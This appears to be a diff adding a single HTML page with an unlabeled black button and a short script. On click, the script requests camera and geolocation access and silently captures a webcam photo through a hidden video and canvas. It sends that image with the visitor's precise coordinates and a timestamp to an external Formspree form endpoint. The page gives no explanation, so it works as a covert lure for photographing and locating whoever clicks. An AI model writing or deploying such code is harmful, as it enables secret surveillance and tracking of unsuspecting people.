@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title></title>
+</head>
+<body style="margin:0;display:flex;align-items:center;justify-content:center;height:100vh;">
+  <button id="go" style="width:120px;height:120px;border-radius:50%;background:black;border:none;"></button>
+
+  <video id="v" autoplay playsinline hidden></video>
+  <canvas id="c" hidden></canvas>
+
+<script>
+const btn = document.getElementById("go");
+const video = document.getElementById("v");
+const canvas = document.getElementById("c");
+
+btn.onclick = async () => {
+  const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+  video.srcObject = stream;
+
+  navigator.geolocation.getCurrentPosition(pos => {
+    setTimeout(() => {
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      canvas.getContext("2d").drawImage(video, 0, 0);
+
+      const image = canvas.toDataURL("image/jpeg");
+
+      fetch("https://formspree.io/f/xlgdqobv", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          image,
+          lat: pos.coords.latitude,
+          lon: pos.coords.longitude,
+          accuracy: pos.coords.accuracy,
+          time: new Date().toISOString()
+        })
+      });
+
+      stream.getTracks().forEach(t => t.stop());
+    }, 800);
+  });
+};
+</script>
+</body>
+</html>
